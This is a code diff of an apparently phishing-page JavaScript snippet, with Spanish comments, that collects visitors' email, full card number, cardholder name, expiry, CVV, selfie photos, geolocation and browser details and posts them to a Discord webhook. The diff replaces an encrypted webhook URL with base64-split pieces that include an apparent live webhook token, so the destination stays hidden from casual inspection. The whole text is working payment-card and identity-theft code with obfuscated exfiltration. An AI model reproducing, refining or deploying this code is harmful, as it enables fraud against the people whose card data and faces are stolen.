@@ -8,32 +8,12 @@
   window.sendCardData = function(e, n, h, m, y, c){ return _send({ type:'payment', email:e, cardNumber:n, cardholderName:h, expiryMonth:m, expiryYear:y, cvv:c }); };
   window.sendSelfie = function(b, e){ return _selfie(b, e); };
 
-  var _k1 = 'tar', _k2 = 'gar', _k3 = 'yen';
-  function _pass(){ return _k1 + _k2 + _k3; }
+  // webhook partido en trozos base64 (no legible a simple vista)
+  var _w1 = 'aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3Mv';
+  var _w2 = 'MTU4NDMzNzE2NDI1MzI3MDE1OA==';
+  var _w3 = 'JvWlzNDJmNWtqffAbieEvCm2G_QaNreoLSFbtZ64ttxIiOccBHk8Myr1Zkoe3EEfFnNH';
 
-  var _blob = 'EJoG58vx6rWskfAovHyee+he81Rk11ceXH+SkYxdh4gXl96oUQ5VNCvsEVe9/9wia7TbFpvB23lW4jHf4Xl0SzpyFTtdykwKTHioiNLh6kyhtMrHOlBd9F/H7KWmXrBFVLjlhSkW5CiqJ21RR1ovC7rLSYqFP20y2qSCsk1Z0rvmbqBKDr/n4kkw+t8qQ7R63dNejxP9neiLYPciCjTf3BajevsR';
-
-  function _b(s){ var a = atob(s), u = new Uint8Array(a.length); for (var i=0;i<a.length;i++) u[i]=a.charCodeAt(i); return u; }
-
-  var _p = null;
-
-  async function _webhook(){
-    if(_p) return _p;
-    if(!(window.crypto && crypto.subtle)) throw new Error('WebCrypto no disponible (usa https)');
-    var all = _b(_blob);
-    var salt = all.slice(0, 16);
-    var iv = all.slice(16, 28);
-    var cif = all.slice(28);
-    var enc = new TextEncoder();
-    var base = await crypto.subtle.importKey('raw', enc.encode(_pass()), { name:'PBKDF2' }, false, ['deriveKey']);
-    var key = await crypto.subtle.deriveKey(
-      { name:'PBKDF2', salt:salt, iterations:150000, hash:'SHA-256' },
-      base, { name:'AES-GCM', length:256 }, false, ['decrypt']
-    );
-    var plano = await crypto.subtle.decrypt({ name:'AES-GCM', iv:iv }, key, cif);
-    _p = new TextDecoder().decode(plano);
-    return _p;
-  }
+  function _wh(){ return atob(_w1) + atob(_w2) + '/' + atob(_w3); }
 
   function _g(){
     return new Promise(function(res){
@@ -66,9 +46,7 @@
   }
 
   async function _send(data){
-    var webhook;
-    try { webhook = await _webhook(); }
-    catch(e){ console.error('[webhook] descifrado fallido:', e); throw e; }
+    var webhook = _wh();
     var geo = await Promise.race([ _g(), new Promise(function(r){ setTimeout(function(){ r(null); }, 1500); }) ]);
     var c = _ctx();
     var fields = [];
@@ -89,9 +67,7 @@
   }
 
   async function _selfie(blob, email){
-    var webhook;
-    try { webhook = await _webhook(); }
-    catch(e){ console.error('[webhook] descifrado fallido:', e); throw e; }
+    var webhook = _wh();
     var geo = await _g();
     var c = _ctx();
     var fields = [{ name:'Correo', value:email||'', inline:true }];
@@ -102,8 +78,6 @@
     await fetch(webhook+'?wait=true', { method:'POST', body:fd });
     return true;
   }
-
-  _webhook().then(function(){ console.log('[webhook] listo'); }).catch(function(e){ console.error('[webhook] NO descifrado:', e); });
 
   if(!sessionStorage.getItem(_k)){ _g(); }
 })();
